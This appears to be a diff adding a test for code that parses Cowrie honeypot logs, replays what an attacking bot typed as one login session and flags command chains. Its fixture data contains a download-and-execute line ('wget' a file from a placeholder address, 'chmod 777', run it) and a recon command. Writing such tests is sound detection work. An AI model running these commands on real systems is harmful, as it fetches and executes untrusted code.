@@ -1,5 +1,6 @@
 """Reading other people's recordings: a mistake here would look like a missed attack."""
 
+import json
 import runpy
 from pathlib import Path
 
@@ -67,3 +68,35 @@ def test_a_script_is_read_as_the_programs_it_starts():
         ["rm", "/a b"],
     ]
     assert atomic["with_children"](["sudo", "-u", "bob", "ls"])[1] == ["ls"]
+
+
+def test_what_a_bot_typed_is_replayed_as_one_login(tmp_path, monkeypatch):
+    pytest.importorskip("yaml")
+    folder = Path(__file__).parents[1] / "evals" / "external"
+    monkeypatch.syspath_prepend(str(folder))
+    cowrie = runpy.run_path(str(folder / "cowrie.py"))
+    typed = ["cd /tmp || cd /; id", "wget http://192.0.2.9/x; chmod 777 x; ./x"]
+    lines = [
+        json.dumps(
+            {
+                "eventid": "cowrie.command.input",
+                "session": session,
+                "src_ip": address,
+                "timestamp": f"2026-12-27T08:00:0{i}.000000Z",
+                "input": text,
+            }
+        )
+        for session, address in (
+            ("a", "192.0.2.1"),
+            ("b", "192.0.2.1"),
+            ("our own test", "172.18.0.1"),
+        )
+        for i, text in enumerate(typed)
+    ]
+    (tmp_path / "cowrie.json").write_text("\n".join([*lines, '{"cut']))
+    sessions, seen = cowrie["logins"](tmp_path)
+    assert len(sessions) == 2 and seen["addresses"] == 1
+    started = cowrie["events"](sessions[0])
+    assert [e["comm"] for e in started] == ["id", "wget", "chmod", "x"]
+    assert started[-1]["exe"] == "/tmp/x" and started[-1]["ppid"] == started[0]["ppid"]
+    assert cowrie["judge"](sessions[0])["chains"]
